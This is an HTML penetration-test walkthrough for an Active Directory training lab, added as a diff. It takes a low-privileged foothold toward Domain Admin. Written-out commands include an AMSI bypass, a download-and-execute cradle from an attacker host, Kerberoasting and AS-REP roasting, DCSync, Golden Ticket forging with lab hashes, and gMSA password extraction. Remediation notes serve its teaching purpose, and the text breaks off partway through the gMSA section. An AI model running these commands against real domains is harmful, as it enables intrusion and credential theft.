@@ -1,0 +1,708 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>CRTP Lab — Detailed Walkthrough Report</title>
+<style>
+  :root{
+    --bg:#0e1320; --panel:#161d2e; --panel2:#1b2438; --border:#2b3550;
+    --text:#dfe6f2; --muted:#96a2ba; --accent:#5b8def;
+    --crit:#e2504f; --high:#e77a52; --med:#e0a53a; --low:#5b8def; --ok:#3fd0a8;
+    --code:#0b0f1a; --radius:12px; --mono:'SF Mono',Consolas,'Roboto Mono',monospace;
+    --sans:-apple-system,BlinkMacSystemFont,'Segoe UI',Roboto,Helvetica,Arial,sans-serif;
+  }
+  *{box-sizing:border-box}
+  body{margin:0;background:var(--bg);color:var(--text);font-family:var(--sans);line-height:1.65}
+  .wrap{max-width:1080px;margin:0 auto;padding:32px 20px 90px}
+  header.hero{border:1px solid var(--border);border-radius:var(--radius);background:linear-gradient(180deg,#1822360a,#161d2e);padding:30px;margin-bottom:24px}
+  .tag{display:inline-block;font-size:12px;color:var(--accent);border:1px solid var(--border);background:#12233f;border-radius:999px;padding:3px 10px;margin-bottom:12px;letter-spacing:.4px}
+  h1{margin:0 0 6px;font-size:29px;font-weight:600;letter-spacing:-.3px}
+  header.hero p{margin:0;color:var(--muted)}
+  h2{font-size:20px;font-weight:600;margin:0}
+  h3{font-size:14px;font-weight:600;margin:18px 0 6px;color:#eaf0fa;text-transform:uppercase;letter-spacing:.5px;border-left:3px solid var(--accent);padding-left:9px}
+  h3.enum{border-left-color:var(--ok)} h3.exp{border-left-color:var(--high)}
+  a{color:var(--accent);text-decoration:none}a:hover{text-decoration:underline}
+  p{margin:8px 0}
+  code{font-family:var(--mono);background:#1d2740;color:#a8c7ff;padding:1.5px 6px;border-radius:5px;font-size:13px}
+  pre{background:var(--code);border:1px solid var(--border);border-radius:10px;padding:13px 15px;overflow-x:auto;margin:8px 0}
+  pre code{background:none;color:#cfe0ff;padding:0;font-size:13px;line-height:1.6;white-space:pre}
+  pre.out{border-color:#243a30;background:#08110d} pre.out code{color:#8fdcbb}
+  .cmd-note{font-size:13.5px;color:var(--muted);margin:2px 0 12px;padding-left:10px;border-left:2px solid var(--border)}
+  .card{background:var(--panel);border:1px solid var(--border);border-radius:var(--radius);padding:18px 20px;margin:14px 0}
+  table{width:100%;border-collapse:collapse;margin:10px 0;font-size:14px}
+  th,td{text-align:left;padding:8px 10px;border-bottom:1px solid var(--border);vertical-align:top}
+  th{color:var(--muted);font-weight:600;font-size:12px;text-transform:uppercase;letter-spacing:.5px}
+  .toc{columns:2;gap:22px;font-size:14px}@media(max-width:640px){.toc{columns:1}}
+  .toc a{display:block;padding:2.5px 0;color:var(--text)}
+  .toc .ph{color:var(--muted);font-weight:600;margin-top:10px;text-transform:uppercase;font-size:11.5px;letter-spacing:.5px}
+  .finding{border:1px solid var(--border);border-top-width:4px;border-radius:12px;background:var(--panel);padding:4px 22px 20px;margin:26px 0}
+  .finding.crit{border-top-color:var(--crit)} .finding.high{border-top-color:var(--high)}
+  .finding.med{border-top-color:var(--med)} .finding.low{border-top-color:var(--low)}
+  .fhead{display:flex;align-items:center;gap:12px;flex-wrap:wrap;margin:16px 0 4px}
+  .fid{font-family:var(--mono);font-size:13px;color:var(--muted);background:var(--code);border:1px solid var(--border);border-radius:7px;padding:3px 9px}
+  .fhead h2{flex:1;min-width:200px}
+  .sev{font-size:11px;font-weight:700;padding:3px 10px;border-radius:6px;letter-spacing:.4px}
+  .sev.crit{background:#3a1414;color:#ff8f8e;border:1px solid #6e2727}
+  .sev.high{background:#3a2114;color:#ffab84;border:1px solid #6e4227}
+  .sev.med{background:#332a10;color:#ffd27a;border:1px solid #66531c}
+  .sev.low{background:#12233f;color:#8fb4ff;border:1px solid #24467d}
+  .meta{font-size:12.5px;color:var(--muted);margin:2px 0 6px}
+  .ii,.rr{border-radius:8px;padding:10px 14px;margin:12px 0;font-size:14px}
+  .ii{background:#2a1414;border:1px solid #5e2a2a} .rr{background:#0f2a20;border:1px solid #1d6b4f}
+  .ii b,.rr b{display:block;font-size:11px;text-transform:uppercase;letter-spacing:.5px;margin-bottom:3px}
+  .ii b{color:#ff9f9e} .rr b{color:#7fe3c4}
+  .note{border-left:3px solid var(--med);background:#241f10;padding:10px 14px;border-radius:0 8px 8px 0;margin:12px 0;font-size:14px}
+  .svgbox{background:var(--code);border:1px solid var(--border);border-radius:var(--radius);padding:14px;overflow-x:auto;margin:12px 0}
+  footer{margin-top:50px;color:var(--muted);font-size:13px;text-align:center;border-top:1px solid var(--border);padding-top:20px}
+</style>
+</head>
+<body>
+<div class="wrap">
+
+<header class="hero">
+  <div class="tag">CRTP LAB · DETAILED PENETRATION-TEST WALKTHROUGH</div>
+  <h1>dollarcorp.moneycorp.local — Full Attack Report</h1>
+  <p>Assumed-breach engagement from a low-privileged foothold. Each finding below walks the full path: what it is → how to enumerate it → how to exploit it (every command explained) → impact → remediation.</p>
+</header>
+
+<div class="card">
+  <h3 style="border:none;padding:0;margin:0 0 8px">Engagement environment</h3>
+  <table>
+    <tr><th>Host</th><th>Role</th><th>IP</th></tr>
+    <tr><td>DC-CHILD</td><td>Child DC · dollarcorp.moneycorp.local</td><td>192.168.56.5</td></tr>
+    <tr><td>DC-ROOT</td><td>Forest root · moneycorp.local</td><td>192.168.56.6</td></tr>
+    <tr><td>DC-FOREST</td><td>Trusting forest · eurocorp.local</td><td>192.168.56.7</td></tr>
+    <tr><td>SRV-01</td><td>Member · SQL + delegation</td><td>192.168.56.21</td></tr>
+    <tr><td>WS-01</td><td>Foothold workstation</td><td>192.168.56.20</td></tr>
+    <tr><td>Kali</td><td>Attacker</td><td>192.168.56.10</td></tr>
+  </table>
+  <p class="meta"><b>Foothold:</b> <code>dollarcorp\studentuser</code> / <code>Passw0rd@123</code> (no admin rights). <b>Goal:</b> Domain Admin → Enterprise Admin → eurocorp.</p>
+</div>
+
+<div class="card">
+  <h3 style="border:none;padding:0;margin:0 0 8px">Contents</h3>
+  <nav class="toc">
+    <span class="ph">Prep</span>
+    <a href="#prep">0. Tooling &amp; PowerShell bypass</a>
+    <span class="ph">Foothold &amp; recon</span>
+    <a href="#f1">1. Domain enumeration</a>
+    <a href="#f2">2. Local privilege escalation</a>
+    <span class="ph">Roasting</span>
+    <a href="#f3">3. Kerberoasting (svc-web)</a>
+    <a href="#f4">4. AS-REP roasting (aspreuser)</a>
+    <span class="ph">ACL / attribute abuse</span>
+    <a href="#f5">5. ACL abuse → appadmin</a>
+    <a href="#f6">6. LAPS read (WS-01)</a>
+    <a href="#f7">7. gMSA read → Domain Admin</a>
+    <a href="#f8">8. GPO abuse</a>
+    <a href="#f9">9. RBCD</a>
+    <span class="ph">Lateral &amp; credentials</span>
+    <a href="#f10">10. Lateral movement</a>
+    <a href="#f11">11. Credential theft (DA session)</a>
+    <span class="ph">Delegation → DA</span>
+    <a href="#f12">12. Unconstrained delegation</a>
+    <a href="#f13">13. Constrained delegation</a>
+    <span class="ph">Domain dominance &amp; persistence</span>
+    <a href="#f14">14. DCSync</a>
+    <a href="#f15">15. Golden / Silver / Diamond</a>
+    <a href="#f16">16. Persistence</a>
+    <span class="ph">Cross-domain &amp; forest</span>
+    <a href="#f17">17. Child → parent (SID history)</a>
+    <a href="#f18">18. Cross-forest</a>
+    <span class="ph">SQL</span>
+    <a href="#f19">19. SQL trust abuse</a>
+  </nav>
+</div>
+
+<div class="svgbox">
+<svg viewBox="0 0 1040 150" width="100%" xmlns="http://www.w3.org/2000/svg" font-family="-apple-system,Segoe UI,Roboto,sans-serif">
+  <defs><marker id="f" viewBox="0 0 10 10" refX="8" refY="5" markerWidth="7" markerHeight="7" orient="auto"><path d="M2 1L8 5L2 9" fill="none" stroke="#7a8aa8" stroke-width="1.6"/></marker></defs>
+  <g font-size="12" text-anchor="middle">
+    <rect x="12" y="52" width="118" height="46" rx="8" fill="#123a33" stroke="#1d9e75"/><text x="71" y="72" fill="#7fe3c4" font-weight="600">studentuser</text><text x="71" y="89" fill="#5cc9a4">foothold</text>
+    <rect x="156" y="52" width="118" height="46" rx="8" fill="#2a2238" stroke="#8b7ff0"/><text x="215" y="72" fill="#cfc7f7" font-weight="600">local admin</text><text x="215" y="89" fill="#a99ff0">WS-01</text>
+    <rect x="300" y="52" width="118" height="46" rx="8" fill="#2a2238" stroke="#8b7ff0"/><text x="359" y="72" fill="#cfc7f7" font-weight="600">appadmin</text><text x="359" y="89" fill="#a99ff0">ACL abuse</text>
+    <rect x="444" y="52" width="118" height="46" rx="8" fill="#3a1414" stroke="#e2504f"/><text x="503" y="72" fill="#ff8f8e" font-weight="600">DCSync</text><text x="503" y="89" fill="#e0908f">krbtgt</text>
+    <rect x="588" y="52" width="118" height="46" rx="8" fill="#3a1414" stroke="#e2504f"/><text x="647" y="72" fill="#ff8f8e" font-weight="600">Domain Admin</text><text x="647" y="89" fill="#e0908f">dollarcorp</text>
+    <rect x="732" y="52" width="118" height="46" rx="8" fill="#3a1414" stroke="#e2504f"/><text x="791" y="72" fill="#ff8f8e" font-weight="600">Enterprise</text><text x="791" y="89" fill="#e0908f">moneycorp</text>
+    <rect x="876" y="52" width="118" height="46" rx="8" fill="#3a1414" stroke="#e2504f"/><text x="935" y="72" fill="#ff8f8e" font-weight="600">eurocorp</text><text x="935" y="89" fill="#e0908f">cross-forest</text>
+    <g stroke="#7a8aa8" stroke-width="1.6" marker-end="url(#f)">
+      <line x1="130" y1="75" x2="154" y2="75"/><line x1="274" y1="75" x2="298" y2="75"/><line x1="418" y1="75" x2="442" y2="75"/>
+      <line x1="562" y1="75" x2="586" y2="75"/><line x1="706" y1="75" x2="730" y2="75"/><line x1="850" y1="75" x2="874" y2="75"/>
+    </g>
+  </g>
+</svg>
+</div>
+
+<!-- ============ PREP ============ -->
+<div class="finding low" id="prep">
+  <div class="fhead"><span class="fid">0</span><h2>Tooling &amp; PowerShell bypass</h2><span class="sev low">Prep</span></div>
+  <p>Stage these tools on the WS-01 foothold (or load them in memory from Kali's web server). <b>Windows:</b> PowerView.ps1, PowerUp.ps1, Rubeus.exe, SafetyKatz.exe / Invoke-Mimikatz.ps1, SharpHound.exe, PowerUpSQL.ps1, SharpGPOAbuse.exe, Powermad.ps1. <b>Kali:</b> Impacket, netexec, evil-winrm, BloodHound, hashcat.</p>
+  <h3 class="exp">Neutralise defenses first</h3>
+<pre><code># Allow scripts in this process only:
+Set-ExecutionPolicy Bypass -Scope Process -Force
+
+# AMSI bypass (obfuscated, so the string itself isn't signatured):
+$a='System.Management.Automation.A'+'msiUtils';$f='amsiInit'+'Failed'
+[Ref].Assembly.GetType($a).GetField($f,'NonPublic,Static').SetValue($null,$true)
+
+# Load a tool in memory from Kali (nothing touches disk):
+IEX (New-Object Net.WebClient).DownloadString('http://192.168.56.10/PowerView.ps1')</code></pre>
+  <p class="cmd-note"><b>Why:</b> Execution Policy blocks script files, AMSI scans script content for known-malicious signatures, and the download cradle avoids writing flagged files to disk where on-disk AV would catch them. See <code>03-recon-and-powershell-bypass.html</code> for every bypass method in depth.</p>
+</div>
+
+<!-- ============ 1. ENUM ============ -->
+<div class="finding med" id="f1">
+  <div class="fhead"><span class="fid">01</span><h2>Domain enumeration</h2><span class="sev med">Medium</span></div>
+  <p class="meta">Phase 1 · do this first — every later attack is chosen from what you find here.</p>
+  <h3>What it is</h3>
+  <p>Any authenticated user can read the bulk of Active Directory. Before exploiting anything, map users, groups, computers, ACLs, delegation, SPNs and trusts so you know the shortest path to Domain Admin.</p>
+
+  <h3 class="enum">Enumeration</h3>
+<pre><code>Import-Module .\PowerView.ps1
+Get-Domain                          # domain name, functional level
+Get-DomainSID                       # SAVE THIS - needed for Golden Tickets
+Get-DomainController                # DC-CHILD (192.168.56.5)
+Get-DomainUser -SPN                 # Kerberoastable accounts
+Get-DomainUser -PreauthNotRequired  # AS-REP roastable accounts
+Get-DomainComputer -Unconstrained   # unconstrained delegation hosts
+Get-DomainUser -TrustedToAuth       # constrained delegation accounts
+Find-InterestingDomainAcl -ResolveGUIDs | ? {$_.IdentityReferenceName -eq 'studentuser'}
+Get-DomainTrust                     # cross-domain / cross-forest trusts</code></pre>
+  <p class="cmd-note"><b>Each command:</b> <code>Get-Domain/-SID</code> establish identity and the SID prefix used to forge tickets later. <code>-SPN</code> and <code>-PreauthNotRequired</code> flag the two "roastable" account types. <code>-Unconstrained</code>/<code>-TrustedToAuth</code> surface delegation. <code>Find-InterestingDomainAcl</code> is the key one — it lists rights your user holds over other objects.</p>
+  <h3>Expected result (this lab)</h3>
+<pre class="out"><code>DomainSID : S-1-5-21-...                     (dollarcorp)
+Kerberoastable : svc-web, svc-sql
+AS-REP         : aspreuser
+Unconstrained  : SRV-01
+Constrained    : svc-sql -> CIFS/dc-child
+ACL (studentuser): GenericAll -> appadmin, GenericWrite -> WS-01
+Trusts: moneycorp.local (ParentChild), eurocorp.local (Forest)</code></pre>
+
+  <h3 class="exp">Full-graph collection (BloodHound)</h3>
+<pre><code># On WS-01:
+.\SharpHound.exe -c All,GPOLocalGroup --zipfilename dcorp
+# Or from Kali:
+bloodhound-python -u studentuser -p 'Passw0rd@123' -d dollarcorp.moneycorp.local -ns 192.168.56.5 -c All</code></pre>
+  <p class="cmd-note"><b>Why:</b> BloodHound turns the raw ACL/session data into a graph — mark <code>studentuser</code> as "Owned" and run "Shortest Path to Domain Admins" to see the <code>studentuser → appadmin → DCSync</code> chain visually.</p>
+  <div class="rr"><b>Remediation</b> You can't stop authenticated reads; detect mass LDAP/SharpHound collection, tier the admin model, and minimise excessive ACLs so the graph has no short paths.</div>
+</div>
+
+<!-- ============ 2. LOCAL PRIVESC ============ -->
+<div class="finding high" id="f2">
+  <div class="fhead"><span class="fid">02</span><h2>Local privilege escalation — unquoted service path</h2><span class="sev high">High</span></div>
+  <p class="meta">Phase 1 · Target: WS-01 · Result: SYSTEM on WS-01</p>
+  <h3>What it is</h3>
+  <p>The service <code>LabVulnSvc</code> has an <b>unquoted</b> <code>ImagePath</code> with a space (<code>C:\Lab Apps\Vuln Service\svc.exe</code>) and a writable intervening folder. Windows, parsing an unquoted path with spaces, tries <code>C:\Lab Apps\Vuln.exe</code> before the real binary — and you can write there.</p>
+
+  <h3 class="enum">Enumeration</h3>
+<pre><code>Import-Module .\PowerUp.ps1
+Invoke-AllChecks</code></pre>
+  <p class="cmd-note"><b>Why:</b> <code>Invoke-AllChecks</code> audits common local-privesc flaws; it will flag <code>LabVulnSvc</code> as an unquoted service path with a modifiable directory.</p>
+<pre class="out"><code>[*] Checking for unquoted service paths...
+ServiceName  : LabVulnSvc
+Path         : C:\Lab Apps\Vuln Service\svc.exe
+ModifiablePath : C:\Lab Apps   (BUILTIN\Users -> write)</code></pre>
+
+  <h3 class="exp">Exploitation</h3>
+<pre><code># 1) Build a payload that makes studentuser a local admin:
+#    (on Kali) msfvenom -p windows/x64/exec CMD='net localgroup administrators dollarcorp\studentuser /add' -f exe -o Vuln.exe
+# 2) Drop it on the path Windows checks first:
+Copy-Item .\Vuln.exe 'C:\Lab Apps\Vuln.exe'
+# 3) Trigger the service (or reboot - it is auto-start):
+Restart-Service LabVulnSvc -ErrorAction SilentlyContinue ; sc.exe start LabVulnSvc</code></pre>
+  <p class="cmd-note"><b>Step by step:</b> the service runs as SYSTEM. Because the path is unquoted, SYSTEM launches <code>C:\Lab Apps\Vuln.exe</code> (your payload) instead of the real binary, running your command with SYSTEM rights — adding your user to local Administrators.</p>
+  <p>Verify: open a new shell and confirm membership:</p>
+<pre><code>net localgroup administrators</code></pre>
+  <div class="ii"><b>Impact</b> SYSTEM on WS-01 → dump local secrets, the machine account, and any cached credentials; begin lateral movement.</div>
+  <div class="rr"><b>Remediation</b> Quote every service <code>binPath</code>; remove write access from intervening directories; run services as least-privilege accounts.</div>
+</div>
+
+<!-- ============ 3. KERBEROAST ============ -->
+<div class="finding high" id="f3">
+  <div class="fhead"><span class="fid">03</span><h2>Kerberoasting — svc-web</h2><span class="sev high">High</span></div>
+  <p class="meta">Phase 2 · Target: svc-web (SPN HTTP/srv-01) · crackable password</p>
+  <h3>What it is</h3>
+  <p>Any user can request a Kerberos service ticket (TGS) for any account that has an SPN. The ticket is encrypted with the service account's password hash, so you can crack it offline to recover the cleartext.</p>
+
+  <h3 class="enum">Enumeration</h3>
+<pre><code>Get-DomainUser -SPN | select samaccountname,serviceprincipalname</code></pre>
+  <p class="cmd-note"><b>Why:</b> lists accounts with an SPN — here <code>svc-web</code> (<code>HTTP/srv-01.dollarcorp.moneycorp.local</code>) and <code>svc-sql</code>.</p>
+
+  <h3 class="exp">Exploitation</h3>
+<pre><code># Windows (Rubeus) - request & extract the hash:
+.\Rubeus.exe kerberoast /user:svc-web /nowrap</code></pre>
+  <p class="cmd-note"><code>kerberoast</code> requests the TGS for svc-web and prints the hash; <code>/nowrap</code> keeps it on one line for copy-paste.</p>
+<pre><code># Crack it offline on Kali:
+hashcat -m 13100 svc-web.hash /usr/share/wordlists/rockyou.txt</code></pre>
+  <p class="cmd-note"><code>-m 13100</code> = Kerberos RC4 TGS. The lab password <code>Summer2026</code> is weak and cracks quickly.</p>
+<pre><code># Alternative - from Kali, no Windows needed:
+impacket-GetUserSPNs dollarcorp.moneycorp.local/studentuser:'Passw0rd@123' -dc-ip 192.168.56.5 -request</code></pre>
+  <div class="ii"><b>Impact</b> Recovers <code>svc-web</code> cleartext (<code>Summer2026</code>) — reusable creds and a stepping stone to delegation abuse.</div>
+  <div class="rr"><b>Remediation</b> Use 25+ char managed passwords or (g)MSAs for SPN accounts; enforce AES; alert on RC4 TGS requests (event 4769).</div>
+</div>
+
+<!-- ============ 4. ASREP ============ -->
+<div class="finding high" id="f4">
+  <div class="fhead"><span class="fid">04</span><h2>AS-REP roasting — aspreuser</h2><span class="sev high">High</span></div>
+  <p class="meta">Phase 2 · Target: aspreuser (pre-auth disabled)</p>
+  <h3>What it is</h3>
+  <p>Accounts with "Do not require Kerberos pre-authentication" set will hand out an AS-REP encrypted with the user's key to anyone who asks — crackable offline, no credentials needed.</p>
+  <h3 class="enum">Enumeration</h3>
+<pre><code>Get-DomainUser -PreauthNotRequired | select samaccountname</code></pre>
+  <p class="cmd-note"><b>Why:</b> returns accounts with the <code>DONT_REQ_PREAUTH</code> flag — here <code>aspreuser</code>.</p>
+  <h3 class="exp">Exploitation</h3>
+<pre><code># Windows:
+.\Rubeus.exe asreproast /user:aspreuser /nowrap
+# Crack:
+hashcat -m 18200 aspreuser.hash /usr/share/wordlists/rockyou.txt
+# Kali alternative (also discovers vulnerable users):
+impacket-GetNPUsers dollarcorp.moneycorp.local/ -usersfile users.txt -dc-ip 192.168.56.5 -no-pass</code></pre>
+  <p class="cmd-note"><code>-m 18200</code> = AS-REP (RC4). Recovers <code>Spring2026</code>.</p>
+  <div class="ii"><b>Impact</b> Recovers <code>aspreuser</code> credentials for reuse.</div>
+  <div class="rr"><b>Remediation</b> Never disable pre-auth; strong passwords; alert on AS-REQ with pre-auth=0 (event 4768).</div>
+</div>
+
+<!-- ============ 5. ACL ABUSE ============ -->
+<div class="finding high" id="f5">
+  <div class="fhead"><span class="fid">05</span><h2>ACL abuse — GenericAll over appadmin</h2><span class="sev high">High</span></div>
+  <p class="meta">Phase 3 · This is the main road to DCSync</p>
+  <h3>What it is</h3>
+  <p>This finding chains <b>three</b> abuses: (1) an <b>abusable ACL</b> — <code>studentuser</code> holds <code>GenericAll</code> over the <code>appadmin</code> user object, so you can reset its password; (2) you then <b>authenticate as appadmin</b> (get/inject its TGT); (3) <code>appadmin</code> holds <b>DCSync (replication) rights</b>, so you dump any account's hash — including <code>krbtgt</code>.</p>
+
+  <h3 class="enum">Enumeration — 1) discover which object you control</h3>
+<pre><code>Import-Module .\PowerView.ps1
+whoami ; whoami /groups                     # confirm you're low-priv studentuser
+
+# build the set of SIDs that represent you (your account + your groups):
+$me = (Get-DomainUser studentuser).objectsid
+$mysids = @($me)
+$mysids += (Get-DomainGroup -MemberIdentity studentuser).objectsid
+
+# find every dangerous right YOU hold anywhere in the domain:
+Find-InterestingDomainAcl -ResolveGUIDs |
+  ? { $_.SecurityIdentifier -in $mysids } |
+  select IdentityReferenceName, ActiveDirectoryRights, ObjectDN</code></pre>
+  <p class="cmd-note"><b>Why:</b> you don't know the target name in advance — this reveals it. The <code>ObjectDN</code> in the result (e.g. <code>CN=Application Admin,CN=Users,…</code>) is how you learn which object you control. It also shows <code>GenericWrite → WS-01</code> (the RBCD path, §9).</p>
+
+  <h3 class="enum">Enumeration — 2) resolve the DN to the real logon name</h3>
+<pre><code>Get-DomainUser -Identity 'CN=Application Admin,CN=Users,DC=dollarcorp,DC=moneycorp,DC=local' |
+  select samaccountname, name, distinguishedname</code></pre>
+  <p class="cmd-note"><b>Why:</b> the DN/CN is the display name (<code>Application Admin</code>); attacks use the <b>sAMAccountName</b> (<code>appadmin</code>). This query resolves one to the other — that's how you learn the target is <code>appadmin</code>.</p>
+
+  <h3 class="exp">Exploitation — 3) reset the password (GenericAll)</h3>
+<pre><code>Set-DomainUserPassword -Identity appadmin -AccountPassword (ConvertTo-SecureString 'Appadmin@123' -AsPlainText -Force)</code></pre>
+  <p class="cmd-note"><b>Why:</b> <code>GenericAll</code> = full control, so you can overwrite appadmin's password. (Stealthier alternative: set a temporary SPN on appadmin and Kerberoast it instead of resetting.)</p>
+
+  <h3 class="exp">Exploitation — 4) authenticate AS appadmin</h3>
+<pre><code>.\Rubeus.exe asktgt /user:appadmin /password:Appadmin@123 /domain:dollarcorp.moneycorp.local /ptt /nowrap</code></pre>
+  <p class="cmd-note"><b>Why:</b> owning appadmin ≠ running as appadmin. <code>asktgt /password … /ptt</code> requests a real TGT for appadmin and injects it into your session, so the next step authenticates to the DC <b>as appadmin</b>. (Equivalent: <code>runas /netonly /user:dollarcorp\appadmin powershell</code> and work in the new window, or pass the creds directly to Impacket from Kali.) <b>Do NOT</b> try <code>Enter-PSSession dc-child</code> as appadmin — appadmin is not an admin on the DC, so WinRM is denied; its only useful power is the DCSync right.</p>
+
+  <h3 class="exp">Exploitation — 5) DCSync with appadmin's replication right</h3>
+<pre><code>Import-Module .\Invoke-Mimikatz.ps1
+Invoke-Mimikatz -Command '"lsadump::dcsync /domain:dollarcorp.moneycorp.local /user:dollarcorp\krbtgt"'
+
+# Kali alternative (passes creds explicitly - no context confusion):
+impacket-secretsdump 'dollarcorp/appadmin:Appadmin@123@192.168.56.5' -just-dc</code></pre>
+  <p class="cmd-note"><b>Why:</b> DCSync impersonates a DC's replication request (<code>DsGetNCChanges</code>) to pull secrets — it needs the replication right (which appadmin has), not admin/shell on the DC. If this returns <code>GetNCChanges: 0x20f7 (8439)</code>, the request ran as studentuser, not appadmin — your TGT injection (step 4) didn't take. Save the <b>krbtgt NTLM + AES256</b> and the <b>domain SID</b> (the krbtgt SID minus its <code>-502</code>) → that's your Golden Ticket material.</p>
+
+  <h3 class="exp">Exploitation — 6) forge a Golden Ticket (→ Domain Admin)</h3>
+<pre><code># Use the krbtgt hash + domain SID straight from the DCSync output above.
+# Example values from this lab's dump:
+#   krbtgt NTLM : b664ab1162dab9e4d999bc36a400d304
+#   krbtgt AES256: 2b0096f78131ba069652cb7599f55c2072be3c9229d92f46aad40456c0107270
+#   domain SID  : S-1-5-21-3017209922-1843412119-1131057763
+
+Invoke-Mimikatz -Command '"kerberos::golden /user:Administrator /domain:dollarcorp.moneycorp.local /sid:S-1-5-21-3017209922-1843412119-1131057763 /krbtgt:b664ab1162dab9e4d999bc36a400d304 /ptt"'
+
+# Stealthier - use the AES256 key instead of the RC4/NTLM hash:
+# Invoke-Mimikatz -Command '"kerberos::golden /user:Administrator /domain:dollarcorp.moneycorp.local /sid:S-1-5-21-3017209922-1843412119-1131057763 /aes256:2b0096f78131ba069652cb7599f55c2072be3c9229d92f46aad40456c0107270 /ptt"'
+
+# Verify you are now Domain Admin:
+klist
+dir \\dc-child.dollarcorp.moneycorp.local\c$
+
+# Kali alternative (forge + use the ticket):
+# impacket-ticketer -nthash b664ab1162dab9e4d999bc36a400d304 -domain-sid S-1-5-21-3017209922-1843412119-1131057763 -domain dollarcorp.moneycorp.local Administrator
+# export KRB5CCNAME=Administrator.ccache
+# impacket-psexec -k -no-pass dollarcorp/Administrator@dc-child.dollarcorp.moneycorp.local</code></pre>
+  <p class="cmd-note"><b>Why:</b> the <code>krbtgt</code> key signs every TGT the domain trusts, so you forge a TGT for <b>any</b> user (here <code>Administrator</code> with Domain Admin groups baked in) entirely <b>offline</b> and inject it with <code>/ptt</code> — this is the <b>Golden Ticket</b> (a forged Pass-the-Ticket). It yields Domain Admin and survives every password reset <b>except</b> krbtgt's. For the full forest takeover, add the Enterprise Admins SID via SID-history: append <code>/sids:&lt;rootSID&gt;-519</code> (see §17).</p>
+
+  <div class="ii"><b>Impact</b> ACL control of <code>appadmin</code> → DCSync → <code>krbtgt</code> hash → Golden Ticket → <b>Domain Admin</b>, then Enterprise Admin. Full domain/forest compromise.</div>
+  <div class="rr"><b>Remediation</b> Audit and remove non-tier-0 write ACLs on privileged objects (<code>Find-InterestingDomainAcl</code>); restrict replication rights to DCs only; alert on <code>DsGetNCChanges</code> from non-DC principals and on password resets of sensitive accounts.</div>
+</div>
+
+<!-- ============ 6. LAPS ============ -->
+<div class="finding high" id="f6">
+  <div class="fhead"><span class="fid">06</span><h2>LAPS password read — WS-01</h2><span class="sev high">High</span></div>
+  <p class="meta">Phase 3 · Alternate route to local admin on WS-01</p>
+  <h3>What it is</h3>
+  <p>LAPS stores each machine's randomized local-admin password in AD (<code>ms-Mcs-AdmPwd</code>). <code>studentuser</code> has delegated read on the Workstations OU, so it can read WS-01's local Administrator password.</p>
+  <h3 class="enum">Enumeration</h3>
+<pre><code># Who can read LAPS on which computers:
+Get-DomainObjectAcl -Identity WS-01 -ResolveGUIDs | ? {$_.ObjectAceType -like '*ms-Mcs-AdmPwd*'}</code></pre>
+  <p class="cmd-note"><b>Why:</b> confirms <code>studentuser</code> has <code>ReadProperty</code> on the <code>ms-Mcs-AdmPwd</code> attribute of WS-01.</p>
+  <h3 class="exp">Exploitation</h3>
+<pre><code># Read the attribute (as studentuser):
+Get-DomainObject -Identity WS-01 -Properties ms-Mcs-AdmPwd
+# From Kali:
+netexec ldap 192.168.56.5 -u studentuser -p 'Passw0rd@123' -d dollarcorp.moneycorp.local -M laps</code></pre>
+  <p class="cmd-note"><b>Why:</b> returns the cleartext local-admin password (<code>L@psP@ss123!</code>). Log into WS-01 as <code>WS-01\Administrator</code> with it, or Pass-the-Hash.</p>
+  <div class="ii"><b>Impact</b> Local admin on WS-01 → LSASS dump / lateral movement.</div>
+  <div class="rr"><b>Remediation</b> Restrict LAPS read to tier-0 admins; audit readers of <code>ms-Mcs-AdmPwd</code>.</div>
+</div>
+
+<!-- ============ 7. gMSA ============ -->
+<div class="finding crit" id="f7">
+  <div class="fhead"><span class="fid">07</span><h2>gMSA password read → Domain Admin</h2><span class="sev crit">Critical</span></div>
+  <p class="meta">Phase 3 · Fast path straight to DA</p>
+  <h3>What it is</h3>
+  <p>The gMSA <code>gmsa-web$</code> allows <code>studentuser</code> to retrieve its managed password, and <code>gmsa-web$</code> is a member of <b>Domain Admins</b>. Retrieving its hash = instant DA.</p>
+  <h3 class="enum">Enumeration</h3>
+<pre><code># No RSAT on WS-01? Enumerate the gMSA with PowerView:
+Get-DomainObject -LDAPFilter '(objectClass=msDS-GroupManagedServiceAccount)' -Properties samaccountname,memberof,'msds-allowedtoretrievemanagedpassword'
+
+# Confirm WHO may read the password, and that gmsa-web$ is a Domain Admin:
+$gmsa = Get-DomainObject -Identity gmsa-web -Properties 'msds-groupmsamembership'
+$sd = New-Object System.DirectoryServices.ActiveDirectorySecurity
+$sd.SetSecurityDescriptorBinaryForm($gmsa.'msds-groupmsamembership')
+$sd.Access | select IdentityReference, ActiveDirectoryRights
+# -&gt; DOLLARCORP\studentuser  GenericAll   (and gmsa-web$ is in Domain Admins)</code></pre>
+  <p class="cmd-note"><b>Why:</b> confirms <code>studentuser</code> is in <code>msDS-GroupMSAMembership</code> (can retrieve the password) and that <code>gmsa-web$</code> is a Domain Admin, so its hash = instant DA.</p>
+
+  <div class="rr" style="border-left-color:#d9822b"><b>Lab gotcha (verified on WS-01):</b> On this box <code>Get-ADServiceAccount</code> fails (no RSAT), <code>GMSAPasswordReader.exe</code> and a plain <code>[ADSI]</code> bind return <i>"An operations error occurred"</i>, DSInternals is not installed, and MD4 was removed from CNG on Server 2022. The working method below reads the blob over a <b>sealed LDAP bind with explicit credentials</b> and decodes it with a self-contained MD4.</div>
+
+  <h3 class="exp">Exploitation</h3>
+<pre><code># 1) Read the managed-password blob over a SEALED bind, passing creds explicitly
+#    (ambient-context / $null,$null negotiates signing-only -> operationsError)
+$path = "LDAP://CN=gmsa-web,CN=Managed Service Accounts,DC=dollarcorp,DC=moneycorp,DC=local"
+$at   = [System.DirectoryServices.AuthenticationTypes]"Secure,Sealing"
+$de   = New-Object System.DirectoryServices.DirectoryEntry($path,'DOLLARCORP\studentuser','Passw0rd@123',$at)
+$de.RefreshCache("msDS-ManagedPassword")
+$blob = [byte[]]$de.Properties["msDS-ManagedPassword"].Value
+$blob.Length    # ~290 = success</code></pre>
+  <p class="cmd-note"><b>Why:</b> the constructed attribute <code>msDS-ManagedPassword</code> is only released over an encrypted (sealed) channel to a principal listed in the membership SD.</p>
+<pre><code># 2a) Decode -> NT hash the easy way IF DSInternals is present:
+Import-Module DSInternals
+ConvertFrom-ADManagedPasswordBlob $blob    # shows SecureCurrentPassword + NT hash
+
